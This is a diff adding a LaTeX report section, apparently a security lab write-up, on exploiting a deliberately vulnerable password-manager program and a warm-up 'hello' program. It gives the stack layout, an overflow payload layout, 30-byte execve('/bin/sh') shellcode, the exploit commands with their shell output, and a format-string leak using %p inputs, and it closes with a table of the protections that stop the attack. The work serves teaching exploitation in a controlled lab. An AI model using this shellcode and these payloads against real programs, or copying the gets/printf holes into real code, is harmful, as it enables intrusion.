@@ -1,0 +1,160 @@
+\lstset{
+  basicstyle=\ttfamily\footnotesize,
+  breaklines=true,
+  columns=fullflexible,
+  frame=single,
+  xleftmargin=0.5em,
+  xrightmargin=0.5em,
+  aboveskip=4pt,
+  belowskip=4pt,
+  keepspaces=true,
+  showstringspaces=false
+}
+
+\section{Stack Smashing}
+\label{sec:stacksmash}
+
+The \texttt{ss/} directory contains a copy of the program with two vulnerabilities from Section~2 intentionally preserved: \texttt{gets(line)} in \texttt{pwm\_interactive\_session} and \texttt{printf(command\_args[j])} in \texttt{pwm\_handle\_command}. All binaries are compiled without stack canaries, with an executable stack, and without PIE. ASLR is disabled via \texttt{./nr.sh} (uses \texttt{setarch -R}).
+
+\subsection{Vulnerability 1: Buffer overflow via \texttt{gets}}
+
+\texttt{pwm\_interactive\_session} declares \texttt{char line[256]} and reads into it with \texttt{gets}, which has no length bound. The buffer address is printed at startup so the exact target is known:
+
+\begin{lstlisting}[language=C]
+char line[256];
+printf("%p\n", line);     /* buffer address printed at startup */
+fflush(stdout);
+while (1) {
+    ...
+    gets(line);           /* reads unlimited bytes */
+}
+\end{lstlisting}
+
+\noindent\textbf{Stack layout} (derived from disassembly of \texttt{pwm\_interactive\_session}; frame is 336 bytes at \texttt{rbp-0x150}):
+
+\vspace{0.5em}
+\begin{tabular}{lll}
+\toprule
+Offset from \texttt{line[0]} & Content & Size \\
+\midrule
+0 & \texttt{line[256]} (input buffer) & 256 B \\
+256 & local variables above \texttt{line} & 32 B \\
+288 & saved RBP & 8 B \\
+296 & saved RIP (overwritten with target) & 8 B \\
+\bottomrule
+\end{tabular}
+
+\vspace{0.5em}
+\noindent\textbf{Exploit mechanics.} The exploit relies on two consecutive \texttt{gets} calls.
+
+The first call receives a 304-byte overflow payload (no newlines):
+
+\begin{lstlisting}
+[NOP x 20][shellcode 30 B][padding 'X' x 206][zeros x 32][fp 'X' x 8][target_addr 8 B]
+\end{lstlisting}
+
+The 32 zero bytes overwrite the local variables between \texttt{line} and the saved RBP (command\_name, command\_args, line\_count, n\_args, r). The \texttt{pwm} pointer sits at \texttt{rbp-0x148}, below \texttt{line} in the frame, and is not reachable by the overflow; it remains NULL because \texttt{init} is never called before the exploit.
+
+The second call reads \texttt{"quit"}, which is processed by \texttt{quit\_command}. Since \texttt{*pwm\,==\,NULL}, the check for \texttt{PWM\_NULL\_STATE} passes, the loop breaks, and \texttt{pwm\_interactive\_session} returns. The \texttt{ret} instruction pops the corrupted saved RIP and jumps to \texttt{line[8]}, landing in the NOP sled and sliding into the shellcode.
+
+\textbf{Shellcode} (\texttt{sc\_x86\_64.s}, 30 bytes). Executes \texttt{execve("/bin/sh", ["/bin/sh", NULL], NULL)} via Linux syscall~59 (\texttt{0x3b}):
+
+\begin{lstlisting}
+xor   %rdx, %rdx
+mov   $0x68732f6e69622f2f, %rbx
+shr   $0x8, %rbx
+push  %rbx
+mov   %rsp, %rdi
+push  %rax                  ; rax=0 from last return (strcmp "quit"==0)
+push  %rdi
+mov   %rsp, %rsi
+mov   $0x3b, %al
+syscall
+\end{lstlisting}
+
+\noindent\textbf{Exploit command:}
+
+\begin{lstlisting}
+ADDR=$(./nr.sh ./pwm < /dev/null | head -1)
+{ python3 sc_xploit_pwm.py sc_x86_64.bin "$ADDR" 288 20;
+  echo "quit"; echo "id"; echo "whoami"; } | ./nr.sh ./pwm
+\end{lstlisting}
+
+\noindent The script writes the payload then sleeps 200\,ms before exiting, ensuring the shell input (\texttt{quit}, \texttt{id}, \texttt{whoami}) arrives in a separate \texttt{read()} call rather than being buffered together with the overflow payload.
+
+\textbf{Result:}
+
+\begin{lstlisting}
+uid=1000(loading) gid=1000(loading) groups=1000(loading),...
+loading
+\end{lstlisting}
+
+\begin{figure}[H]
+  \centering
+  \fbox{\rule{0pt}{4cm}\rule{0.85\textwidth}{0pt}}
+  \caption{Terminal showing the \texttt{pwm} stack-smashing exploit spawning a shell and executing \texttt{id} and \texttt{whoami}}
+  \label{fig:exploit_pwm}
+\end{figure}
+
+\subsection{Warm-up: \texttt{hello}}
+
+Before tackling \texttt{pwm}, the same shellcode was tested on a simpler single-shot program \texttt{hello.c} that has both vulnerabilities but no loop, making the mechanics easier to verify.
+
+\begin{lstlisting}[language=C]
+char name[128];
+printf("%p\n", name);   /* buffer address printed */
+gets(name);             /* reads unlimited bytes */
+printf(name);           /* format string vulnerability */
+\end{lstlisting}
+
+\noindent Stack layout: \texttt{name[128]} + saved FP (8 B) + saved RIP (8 B), so \texttt{fp\_offset = 128}. The address is printed at startup and changes each run. Exploit:
+
+\begin{lstlisting}
+ADDR=$(./nr.sh ./hello < /dev/null | head -1)
+{ python3 sc_xploit.py sc_x86_64.bin "$ADDR" 128 20;
+  echo "id"; echo "whoami"; } | ./nr.sh ./hello
+\end{lstlisting}
+
+\begin{lstlisting}
+uid=1000(loading) gid=1000(loading) groups=1000(loading),...
+loading
+\end{lstlisting}
+
+\noindent Because \texttt{hello} is a one-shot program (no loop), there is no need for a \texttt{quit} command to trigger the return -- \texttt{main} simply returns after the two \texttt{printf} calls.
+
+\begin{figure}[H]
+  \centering
+  \fbox{\rule{0pt}{4cm}\rule{0.85\textwidth}{0pt}}
+  \caption{Terminal showing the \texttt{hello} warm-up exploit with \texttt{fp\_offset = 128}}
+  \label{fig:exploit_hello}
+\end{figure}
+
+\subsection{Vulnerability 2: Format string information leak}
+
+The format string vulnerability in \texttt{pwm\_handle\_command} leaks stack values when a user passes \texttt{\%p.\%p.\%p.\%p.\%p} as an argument:
+
+\begin{lstlisting}
+>> Command: 'help' [ '0x7ffff7e045c0.(nil).0x78.0x1.0x7fffffffd7f8' ]
+\end{lstlisting}
+
+This leaks stack addresses. Combined with the \texttt{gets} overflow, an attacker can first call the format string path to recover the actual buffer address (defeating ASLR if it were enabled), then construct the overflow payload with the leaked address.
+
+\begin{figure}[H]
+  \centering
+  \fbox{\rule{0pt}{3cm}\rule{0.85\textwidth}{0pt}}
+  \caption{Format string leak: passing \texttt{\%p.\%p.\%p.\%p.\%p} as a command argument leaks stack pointers}
+  \label{fig:format_string_leak}
+\end{figure}
+
+\subsection{Protection mechanisms}
+
+\begin{tabular}{lll}
+\toprule
+Protection & Enabled with & Effect on this attack \\
+\midrule
+Stack canary & \texttt{CANARIES=1} & Corrupted canary aborts before \texttt{ret} \\
+Non-executable stack & \texttt{NOXSTACK=1} & Jumping into shellcode on the stack faults \\
+PIE & \texttt{PIE=1} & Randomises binary base; format string leak defeats it \\
+ASLR & system-level & Randomises stack; \texttt{printf("\%p\textbackslash n", line)} defeats it \\
+\bottomrule
+\end{tabular}
